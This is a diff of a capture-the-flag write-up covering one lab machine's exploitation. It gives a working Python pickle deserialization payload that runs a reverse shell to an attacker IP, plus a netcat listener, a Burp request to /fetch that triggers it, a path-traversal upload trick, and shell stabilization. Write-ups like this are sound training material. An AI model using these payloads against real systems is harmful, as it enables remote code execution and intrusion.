@@ -215,14 +215,14 @@ http://incognito.com/secret/upload/
 
 
 
-## 💥 2. Exploitation (Python Pickle Deserialization)
+## 💥 Exploitation: Python Pickle Deserialization (RCE)
 
-Intercepting the game rating functionality on the main site revealed a POST request to `/fetch` that loads serialized files using Python's `pickle` library. Meanwhile, `https://incognito.com` allows arbitrary file uploads vulnerable to Path Traversal.
+### 1. Payload Creation
+We identified an insecure deserialization vulnerability where the backend processes Python `pickle` files. Using a custom Python script (`payload.py`), we generate a serialized payload that executes a reverse shell back to our attacker machine (`192.168.132.225` on port `4444`).
 
-### Payload Generation
-A malicious serialized Python pickle payload was generated to execute a reverse shell:
-
+**`payload.py`:**
 ```python
+#!/usr/bin/python
 import cPickle
 import sys
 import base64
@@ -233,26 +233,70 @@ COMMAND = sys.argv[1] if len(sys.argv) > 1 else DEFAULT_COMMAND
 class PickleRce(object):
     def __reduce__(self):
         import os
-        return (os.system,(COMMAND,))
+        return (os.system, (COMMAND,))
 
 print(cPickle.dumps(PickleRce()))
 ```
 
-### Triggering RCE
-1. Start a Netcat listener on the attacking machine:
-   ```bash
-   nc -lvnp 4444
-   ```
-2. Upload `exploit.pkl` via `/secret/upload` using Path Traversal (`../../../../var/upload/games/exploit.pkl`) in the filename parameter.
-3. Modify the `/fetch` request in Burp Suite to point to the uploaded payload, triggering deserialization and returning a reverse shell as `www-data`.
+We run the script using `python2` to generate the raw pickle bytecode and save it into a file named `final.pkl`:
 
-Stabilize the shell:
+```bash
+python2 payload.py > final.pkl
+```
+
+![Pickle Payload Template](PoC/1_pickle_payload_code.png)
+*Figure 1: Python Pickle RCE payload generator script.*
+
+---
+
+### 2. Triggering the Payload & Gaining Initial Access
+After uploading `final.pkl` to `/var/upload/final.pkl`, we start a Netcat listener on our local machine:
+
+```bash
+nc -lvnp 4444
+```
+
+Next, we intercept the request in **Burp Suite Repeater** and send a `POST` request to the `/fetch` endpoint with the JSON payload pointing to our uploaded file:
+
+```http
+POST /fetch HTTP/1.1
+Host: 10.48.181.11
+Content-Type: application/json
+Content-Length: 34
+
+{
+  "object":"/var/upload/final.pkl"
+}
+```
+
+![Burp Suite Trigger](PoC/2_burp_fetch_trigger.png)
+*Figure 2: Triggering pickle deserialization via the `/fetch` API endpoint in Burp Repeater.*
+
+As soon as the request is sent, the server deserializes `final.pkl`, executing our reverse shell command and connecting back as `www-data`:
+
+![Reverse Shell Connection](PoC/3_reverse_shell_listener.png)
+*Figure 3: Generating the payload and catching the reverse shell via Netcat.*
+
+---
+
+### 3. Shell Stabilization & User Flag (`user.txt`)
+To get an interactive TTY shell, we spawn bash using Python:
+
 ```bash
 python3 -c 'import pty; pty.spawn("/bin/bash")'
 export TERM=xterm
 ```
 
----
+Navigating to `/home`, we find two user directories: `dev1` and `dev2`. While `dev1` gives a `Permission denied` error, we have access to `dev2`, where we retrieve the `user.txt` flag:
+
+```bash
+cd /home/dev2
+cat user.txt
+```
+
+![User Flag](PoC/4_user_flag.png)
+*Figure 4: Stabilizing the shell and retrieving `user.txt` from `/home/dev2`.*
+
 
 ## 🚪 3. Lateral Movement (Port Knocking)
 
